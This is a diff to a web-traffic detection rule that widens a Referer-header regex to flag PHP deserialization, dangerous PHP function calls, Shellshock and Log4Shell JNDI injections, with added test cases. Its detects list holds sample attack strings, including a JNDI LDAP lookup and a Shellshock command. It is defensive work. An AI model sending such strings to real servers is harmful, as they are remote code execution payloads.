@@ -4,12 +4,16 @@ family = "attack-command"
 action = "observe"
 technique = "T1190"
 field = "referer"
-pattern = '''\(\)\s*\{\s*(?::\s*)?;\s*\}\s*;|\$\{(jndi|\$\{|env:|lower:)'''
+pattern = '''\ba:\d{1,3}:\{[si]:\d{1,3}[:;]|\b[OC]:\d{1,4}:\\?"[\w\\]|\b(?:eval|assert|system|passthru|shell_exec|base64_decode|file_put_contents|call_user_func(?:_array)?)\s*\(\s*(?:\\?['"]|[$@]|\w{3,40}\()|\(\)\s*\{[^}]{0,80};\s*\}\s*;|\$\{(jndi|\$\{|env:|lower:)'''
 detects = [
+  '''abc|a:2:{s:3:"num";s:1:"1";}''',
+  '''() { foo;};echo;''',
   '''${jndi:ldap://203.0.113.5/a}''',
   '''() { :; }; /bin/ping 203.0.113.5''',
 ]
 ignores = [
+  '''https://www.example.org/search?q=union+select+tutorial''',
+  '''https://example.org/docs/assert()''',
   '''https://www.example.org/search?q=jndi+ldap''',
   '''https://www.example.org/a(b){c}''',
 ]
